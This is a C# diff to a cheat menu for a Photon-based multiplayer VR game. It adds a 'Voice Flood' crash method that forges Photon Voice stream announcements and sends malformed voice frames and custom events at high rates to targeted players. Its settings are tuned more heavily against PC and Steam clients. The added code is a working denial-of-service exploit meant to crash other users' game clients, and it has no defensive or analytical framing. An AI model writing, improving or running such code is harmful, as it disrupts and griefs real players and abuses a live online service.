@@ -365,6 +365,10 @@ namespace iiMenu.Modules.Categories
         public static int lagTypeIndex;
         public static readonly string[] LagTypeNames = { "Default", "Backup", "Best" };
 
+        public static int crashTypeIndex;
+        public static readonly string[] CrashTypeNames = { "Voice Flood", "Steam" };
+        public static void ApplyCrashType(int index) => crashTypeIndex = index;
+
         public class LagMethod
         {
             public string Name;
@@ -597,6 +601,8 @@ namespace iiMenu.Modules.Categories
         {
             public static readonly CrashMethod[] Methods =
             {
+                new CrashMethod("Voice Flood", target => StartVoiceFlood(target)),
+
                 // Steam voice crash. Only ever targets Steam/PC/Rift players; Quest clients are skipped.
                 new CrashMethod("Steam", target =>
                 {
@@ -696,7 +702,7 @@ namespace iiMenu.Modules.Categories
 
             private static float _lastMissingWarn;
 
-            public static CrashMethod Current => Methods == null || Methods.Length == 0 ? null : Methods[lagTypeIndex >= 0 && lagTypeIndex < Methods.Length ? lagTypeIndex : 0];
+            public static CrashMethod Current => Methods == null || Methods.Length == 0 ? null : Methods[crashTypeIndex >= 0 && crashTypeIndex < Methods.Length ? crashTypeIndex : 0];
 
             public static void Run(object target)
             {
@@ -714,6 +720,602 @@ namespace iiMenu.Modules.Categories
             }
         }
 
+        private const byte FloodSignalCode = 186;
+        private const int FloodHeaderSize = 4;
+        private const int FloodMaxStreams = 16;
+        private const int FloodStreamIdFloor = 200;
+        private const int FloodStreamIdSpread = 30;
+        private const int FloodSequenceStep = 127;
+        private const int FloodSampleRate = 24000;
+        private const int FloodChannels = 2;
+        private const int FloodFrameDurationUs = 60000;
+        private const int FloodBitrate = 30000;
+        private const byte FloodTocByte = 0x1C;
+        private const int FloodMaxBurst = 6;
+        private const float FloodInfoSettle = 0.25f;
+        private const float FloodRejoinDelay = 0.6f;
+        private const float FloodRejoinTimeout = 15f;
+        private const float FloodConnectRetry = 6f;
+        private const float FloodBaseTimeout = 120f;
+        private const int FloodSignalPayloadLength = 0;
+        private const string FloodSignalPlaceholder = "flood";
+
+        private const int FloodDefaultStreams = 1;
+        private const int FloodPcStreams = 10;
+        private const float FloodFrameRate = 440f;
+        private const float FloodSignalRate = 440f;
+        private const float FloodDefaultWindow = 60f;
+        private const float FloodPcWindow = 120f;
+        private const float FloodDefaultPostWait = 10f;
+        private const float FloodPcPostWait = 60f;
+
+        private static readonly object floodLock = new object();
+        private static readonly HashSet<int> floodMainTargets = new HashSet<int>();
+        private static readonly HashSet<int> floodClearedVoices = new HashSet<int>();
+        private static readonly HashSet<int> floodInformedVoices = new HashSet<int>();
+        private static readonly byte[] floodSteps = new byte[FloodMaxStreams];
+        private static bool floodRunning;
+        private static byte floodStreamRoot;
+        private static int floodStreamTotal;
+        private static int floodStreamCursor;
+        private static double floodNextFrameSlot;
+        private static double floodNextSignalSlot;
+        private static Recorder floodRecorder;
+        private static bool floodRecorderWasRecording;
+        private static bool floodRecorderStopped;
+
+        public static bool StartVoiceFlood(object target)
+        {
+            if (!Networking.InRoom || !PhotonNetwork.InRoom)
+                return false;
+
+            List<int> actors = ResolveFloodTargets(target);
+            if (actors.Count == 0)
+                return false;
+
+            lock (floodLock)
+            {
+                for (int i = 0; i < actors.Count; i++)
+                    floodMainTargets.Add(actors[i]);
+            }
+
+            if (floodRunning)
+                return true;
+
+            if (Coroutines.instance == null)
+            {
+                lock (floodLock)
+                    floodMainTargets.Clear();
+                return false;
+            }
+
+            floodRunning = true;
+            Coroutines.instance.StartCoroutine(VoiceFloodRoutine());
+            return true;
+        }
+
+        private static List<int> ResolveFloodTargets(object target)
+        {
+            List<int> actors = new List<int>();
+
+            void AddActor(int actor)
+            {
+                if (actor > 0 && actor != PhotonNetwork.LocalPlayer.ActorNumber && !actors.Contains(actor))
+                    actors.Add(actor);
+            }
+
+            switch (target)
+            {
+                case VRRig rig:
+                    if (rig != null && rig.Creator != null)
+                        AddActor(rig.Creator.ActorNumber);
+                    break;
+
+                case NetPlayer netPlayer:
+                    AddActor(netPlayer.ActorNumber);
+                    break;
+
+                case Player player:
+                    AddActor(player.ActorNumber);
+                    break;
+
+                case int actor:
+                    AddActor(actor);
+                    break;
+
+                case int[] actorList:
+                    foreach (int entry in actorList)
+                        AddActor(entry);
+                    break;
+
+                default:
+                    foreach (Player player in PhotonNetwork.PlayerListOthers)
+                        AddActor(player.ActorNumber);
+                    break;
+            }
+
+            return actors;
+        }
+
+        private static List<int> CurrentFloodGameTargets()
+        {
+            List<int> targets = new List<int>();
+            if (PhotonNetwork.CurrentRoom == null)
+                return targets;
+
+            lock (floodLock)
+            {
+                foreach (int actor in floodMainTargets)
+                {
+                    Player player = PhotonNetwork.CurrentRoom.GetPlayer(actor, false);
+                    if (player != null && !player.IsInactive && !player.IsLocal)
+                        targets.Add(actor);
+                }
+            }
+            return targets;
+        }
+
+        private static List<int> CurrentFloodVoiceTargets()
+        {
+            List<int> targets = new List<int>();
+            foreach (int actor in CurrentFloodGameTargets())
+            {
+                int voiceActor = MainToVoiceActor(actor);
+                if (voiceActor > 0 && !targets.Contains(voiceActor))
+                    targets.Add(voiceActor);
+            }
+            return targets;
+        }
+
+        private static bool FloodTargetsArePc(List<int> gameTargets)
+        {
+            if (PhotonNetwork.CurrentRoom == null)
+                return false;
+
+            foreach (int actor in gameTargets)
+            {
+                Player player = PhotonNetwork.CurrentRoom.GetPlayer(actor, false);
+                if (player == null)
+                    continue;
+
+                NetPlayer netPlayer = PlayerToNetPlayer(player);
+                VRRig rig = netPlayer == null ? null : GetVRRigFromPlayer(netPlayer);
+                if (rig == null)
+                    continue;
+
+                PlatformType platform = rig.GetPlatform();
+                if (platform == PlatformType.Steam || platform == PlatformType.PC || platform == PlatformType.Rift)
+                    return true;
+            }
+            return false;
+        }
+
+        private static int LocalVoiceViewId()
+        {
+            try
+            {
+                RigContainer container = VRRigCache.Instance?.localRig;
+                PhotonVoiceView voiceView = container?.Voice;
+                PhotonView view = voiceView != null ? voiceView.GetComponent<PhotonView>() : null;
+
+                if (view == null)
+                    view = References.LocalRig.GetPhotonView();
+
+                if (view != null && view.ViewID > 0 && view.Owner != null &&
+                    view.Owner.ActorNumber == PhotonNetwork.LocalPlayer.ActorNumber)
+                    return view.ViewID;
+            }
+            catch { }
+
+            return 0;
+        }
+
+        private static void ResetFloodVoiceTracking()
+        {
+            lock (floodLock)
+            {
+                floodClearedVoices.Clear();
+                floodInformedVoices.Clear();
+            }
+        }
+
+        private static void ResetFloodState()
+        {
+            lock (floodLock)
+            {
+                floodMainTargets.Clear();
+                floodClearedVoices.Clear();
+                floodInformedVoices.Clear();
+                floodStreamTotal = 0;
+                floodStreamCursor = 0;
+                Array.Clear(floodSteps, 0, floodSteps.Length);
+            }
+
+            floodNextFrameSlot = 0;
+            floodNextSignalSlot = 0;
+        }
+
+        private static void FinishVoiceFlood()
+        {
+            RestoreFloodVoice();
+            ResetFloodState();
+            lock (floodLock)
+                floodRunning = false;
+        }
+
+        private static void StopFloodMicrophone(PhotonVoiceNetwork voice)
+        {
+            try
+            {
+                floodRecorder = voice?.PrimaryRecorder;
+                if (floodRecorder == null)
+                    return;
+
+                floodRecorderWasRecording = floodRecorder.IsRecording;
+                floodRecorder.AutoStart = false;
+                if (floodRecorder.IsRecording)
+                    floodRecorder.StopRecording();
+                floodRecorderStopped = true;
+            }
+            catch { }
+        }
+
+        private static void RestoreFloodVoice()
+        {
+            try
+            {
+                if (floodRecorderStopped && floodRecorder != null)
+                {
+                    floodRecorder.AutoStart = true;
+                    if (floodRecorderWasRecording && !floodRecorder.IsRecording)
+                        floodRecorder.StartRecording();
+                }
+                floodRecorderStopped = false;
+                floodRecorder = null;
+
+                PhotonVoiceNetwork voice = PhotonVoiceNetwork.Instance;
+                if (PhotonNetwork.InRoom && voice?.Client != null && voice.Client.State != ClientState.Joined)
+                {
+                    try { voice.ConnectAndJoinRoom(); } catch { }
+                }
+            }
+            catch { }
+        }
+
+        private static void SendFloodClearAndInfos(LoadBalancingTransport transport, List<int> voiceTargets, int streams, int viewId)
+        {
+            if (transport == null || voiceTargets.Count == 0)
+                return;
+
+            List<int> pendingClear = new List<int>();
+            List<int> pendingInfo = new List<int>();
+
+            lock (floodLock)
+            {
+                foreach (int actor in voiceTargets)
+                {
+                    if (floodClearedVoices.Add(actor))
+                        pendingClear.Add(actor);
+                    if (floodInformedVoices.Add(actor))
+                        pendingInfo.Add(actor);
+                }
+            }
+
+            if (pendingClear.Count > 0)
+            {
+                byte[] ids = new byte[256];
+                for (int i = 0; i < ids.Length; i++)
+                    ids[i] = (byte)i;
+
+                try
+                {
+                    transport.OpRaiseEvent(Photon.Voice.VoiceEvent.Code,
+                        new object[] { (byte)0, (byte)2, ids },
+                        new RaiseEventOptions { TargetActors = pendingClear.ToArray() },
+                        SendOptions.SendReliable);
+                }
+                catch { }
+            }
+
+            if (pendingInfo.Count > 0)
+            {
+                try
+                {
+                    object[] entries = new object[streams];
+                    for (int i = 0; i < streams; i++)
+                    {
+                        entries[i] = new Dictionary<byte, object>
+                        {
+                            { 1, (byte)(floodStreamRoot + i) },
+                            { 2, FloodSampleRate },
+                            { 3, FloodChannels },
+                            { 4, FloodFrameDurationUs },
+                            { 5, FloodBitrate },
+                            { 6, 0 },
+                            { 7, 0 },
+                            { 8, 0 },
+                            { 9, 0 },
+                            { 10, viewId },
+                            { 11, (byte)0 },
+                            { 12, Codec.AudioOpus }
+                        };
+                    }
+
+                    transport.OpRaiseEvent(Photon.Voice.VoiceEvent.Code,
+                        new object[] { (byte)0, (byte)1, entries },
+                        new RaiseEventOptions { TargetActors = pendingInfo.ToArray() },
+                        SendOptions.SendReliable);
+                }
+                catch { }
+            }
+        }
+
+        private static bool TakeFloodSlot(ref double nextSlot, double now, double interval)
+        {
+            if (now > nextSlot + 1.0)
+                nextSlot = now;
+            if (now < nextSlot)
+                return false;
+            nextSlot += interval;
+            return true;
+        }
+
+        private static void SendFloodVoiceFrame(LoadBalancingTransport transport, List<int> targets, byte[] frame, byte[] steps)
+        {
+            if (transport == null || targets.Count == 0 || frame == null)
+                return;
+
+            int cursor;
+            lock (floodLock)
+            {
+                if (floodStreamTotal < 1)
+                    return;
+                cursor = floodStreamCursor;
+                floodStreamCursor = (floodStreamCursor + 1) % floodStreamTotal;
+                floodSteps[cursor] = (byte)((floodSteps[cursor] + FloodSequenceStep) & 255);
+            }
+
+            frame[1] = (byte)(floodStreamRoot + cursor);
+            frame[2] = floodSteps[cursor];
+
+            try
+            {
+                transport.OpRaiseEvent(Photon.Voice.VoiceEvent.FrameCode, frame,
+                    new RaiseEventOptions { TargetActors = targets.ToArray() },
+                    SendOptions.SendReliable);
+            }
+            catch { }
+        }
+
+        private static void PumpFloodSignal(double now, float rate, object payload)
+        {
+            if (rate <= 0f)
+                return;
+
+            List<int> targets = CurrentFloodGameTargets();
+            if (targets.Count == 0)
+                return;
+
+            double interval = 1.0 / rate;
+            int burst = 0;
+            while (burst < FloodMaxBurst && TakeFloodSlot(ref floodNextSignalSlot, now, interval))
+            {
+                try
+                {
+                    ManagerRegistry.NetworkingClient.OpRaiseEvent(FloodSignalCode, payload,
+                        new RaiseEventOptions { TargetActors = targets.ToArray() },
+                        SendOptions.SendReliable);
+                }
+                catch { }
+                burst++;
+            }
+        }
+
+        private static IEnumerator VoiceFloodRoutine()
+        {
+            double started = Time.time;
+            PhotonVoiceNetwork voice = PhotonVoiceNetwork.Instance;
+            int viewId = LocalVoiceViewId();
+            List<int> initialTargets = CurrentFloodGameTargets();
+
+            if (voice?.Client == null || viewId <= 0 || initialTargets.Count == 0)
+            {
+                FinishVoiceFlood();
+                yield break;
+            }
+
+            bool usePcProfile = FloodTargetsArePc(initialTargets);
+            int streams = Mathf.Clamp(usePcProfile ? FloodPcStreams : FloodDefaultStreams, 1, FloodMaxStreams);
+            float signalRate = FloodSignalRate;
+            float windowSeconds = usePcProfile ? FloodPcWindow : FloodDefaultWindow;
+            float postWait = usePcProfile ? FloodPcPostWait : FloodDefaultPostWait;
+            double timeout = FloodBaseTimeout;
+            double requiredTimeout = windowSeconds + postWait + 45f;
+            if (timeout < requiredTimeout)
+                timeout = requiredTimeout;
+
+            lock (floodLock)
+            {
+                floodStreamRoot = (byte)(FloodStreamIdFloor + Random.Range(0, FloodStreamIdSpread));
+                floodStreamTotal = streams;
+                floodStreamCursor = 0;
+                Array.Clear(floodSteps, 0, floodSteps.Length);
+                floodClearedVoices.Clear();
+                floodInformedVoices.Clear();
+            }
+            floodNextFrameSlot = 0;
+            floodNextSignalSlot = 0;
+            ResetFloodVoiceTracking();
+
+            byte[] frame = new byte[5];
+            frame[0] = FloodHeaderSize;
+            frame[3] = 0;
+            frame[4] = FloodTocByte;
+            object signalPayload = FloodSignalPayloadLength > 0
+                ? (object)new byte[FloodSignalPayloadLength]
+                : new object[] { FloodSignalPlaceholder };
+
+            StopFloodMicrophone(voice);
+
+            if (voice.Client.State == ClientState.Joined && voice.Client.CurrentRoom != null && !usePcProfile)
+            {
+                SendFloodClearAndInfos(voice.Client, CurrentFloodVoiceTargets(), streams, viewId);
+                yield return new WaitForSeconds(FloodInfoSettle);
+            }
+            else
+            {
+                try { voice.Disconnect(); } catch { }
+
+                double connectDeadline = Time.time + FloodRejoinTimeout;
+                double nextConnect = Time.time + FloodConnectRetry;
+
+                while (Time.time < connectDeadline)
+                {
+                    if (Time.time - started > timeout)
+                    {
+                        FinishVoiceFlood();
+                        yield break;
+                    }
+
+                    double now = Time.time;
+                    List<int> current = CurrentFloodGameTargets();
+                    if (current.Count == 0)
+                    {
+                        // Targets left before the flood started.
+                        FinishVoiceFlood();
+                        yield break;
+                    }
+                    PumpFloodSignal(now, signalRate, signalPayload);
+
+                    if (voice.Client == null)
+                    {
+                        FinishVoiceFlood();
+                        yield break;
+                    }
+
+                    if (voice.Client.State == ClientState.Joined && voice.Client.CurrentRoom != null &&
+                        voice.Client.CurrentRoom.PlayerCount >= 2)
+                    {
+                        List<int> voiceTargets = CurrentFloodVoiceTargets();
+                        if (voiceTargets.Count == 0)
+                        {
+                            FinishVoiceFlood();
+                            yield break;
+                        }
+
+                        ResetFloodVoiceTracking();
+                        SendFloodClearAndInfos(voice.Client, voiceTargets, streams, viewId);
+                        yield return new WaitForSeconds(FloodRejoinDelay);
+                        SendFloodClearAndInfos(voice.Client, CurrentFloodVoiceTargets(), streams, viewId);
+                        yield return new WaitForSeconds(FloodInfoSettle);
+                        break;
+                    }
+
+                    if (voice.Client.State == ClientState.Disconnected || now >= nextConnect)
+                    {
+                        try { voice.ConnectAndJoinRoom(); } catch { }
+                        nextConnect = now + FloodConnectRetry;
+                    }
+
+                    yield return null;
+                }
+
+                if (voice.Client == null || voice.Client.State != ClientState.Joined)
+                {
+                    FinishVoiceFlood();
+                    yield break;
+                }
+            }
+
+            double floodStart = Time.time;
+            bool dropped = false;
+
+            while (true)
+            {
+                double now = Time.time;
+                if (now - started > timeout)
+                {
+                    FinishVoiceFlood();
+                    yield break;
+                }
+
+                if (voice.Client == null)
+                {
+                    FinishVoiceFlood();
+                    yield break;
+                }
+
+                List<int> currentTargets = CurrentFloodGameTargets();
+                if (currentTargets.Count == 0 || now - floodStart > windowSeconds)
+                    break;
+
+                PumpFloodSignal(now, signalRate, signalPayload);
+
+                if (voice.Client.State != ClientState.Joined)
+                {
+                    if (!dropped)
+                    {
+                        dropped = true;
+                        yield return new WaitForSeconds(FloodRejoinDelay);
+                        try { voice.ConnectAndJoinRoom(); } catch { }
+                    }
+
+                    if (voice.Client.State != ClientState.Joined)
+                    {
+                        yield return null;
+                        continue;
+                    }
+                }
+
+                if (dropped)
+                {
+                    dropped = false;
+                    ResetFloodVoiceTracking();
+                    SendFloodClearAndInfos(voice.Client, CurrentFloodVoiceTargets(), streams, viewId);
+                    yield return new WaitForSeconds(FloodInfoSettle);
+                    continue;
+                }
+
+                List<int> voiceTargets = CurrentFloodVoiceTargets();
+                if (voiceTargets.Count == 0)
+                {
+                    yield return null;
+                    continue;
+                }
+
+                bool hasNewTarget = false;
+                lock (floodLock)
+                {
+                    foreach (int actor in voiceTargets)
+                    {
+                        if (!floodClearedVoices.Contains(actor) || !floodInformedVoices.Contains(actor))
+                        {
+                            hasNewTarget = true;
+                            break;
+                        }
+                    }
+                }
+                if (hasNewTarget)
+                {
+                    SendFloodClearAndInfos(voice.Client, voiceTargets, streams, viewId);
+                    yield return new WaitForSeconds(FloodInfoSettle);
+                    continue;
+                }
+
+                double frameInterval = 1.0 / FloodFrameRate;
+                int burst = 0;
+                while (burst < FloodMaxBurst && TakeFloodSlot(ref floodNextFrameSlot, now, frameInterval))
+                {
+                    SendFloodVoiceFrame(voice.Client, voiceTargets, frame, floodSteps);
+                    burst++;
+                }
+
+                yield return null;
+            }
+
+            yield return new WaitForSeconds(postWait);
+            FinishVoiceFlood();
+        }
 
         private static float notifyTime;
 
